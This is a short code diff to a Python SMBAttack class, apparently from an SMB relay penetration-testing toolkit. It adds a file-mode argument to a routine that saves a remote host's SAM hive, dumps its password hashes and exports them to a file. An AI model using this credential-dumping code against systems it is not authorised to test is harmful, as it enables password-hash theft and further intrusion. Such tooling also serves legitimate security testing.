@@ -198,7 +198,7 @@ class SMBAttack(ProtocolAttack):
                         bootKey = remoteOps.getBootKey()
                         remoteOps._RemoteOperations__serviceDeleted = True
                         samFileName = remoteOps.saveSAM()
-                        samHashes = SAMHashes(samFileName, bootKey, isRemote = True)
+                        samHashes = SAMHashes(samFileName, bootKey, isRemote=True, mode='rb')
                         samHashes.dump()
                         samHashes.export(self.__SMBConnection.getRemoteHost()+'_samhashes')
                         LOG.info("Done dumping SAM hashes for host: %s", self.__SMBConnection.getRemoteHost())
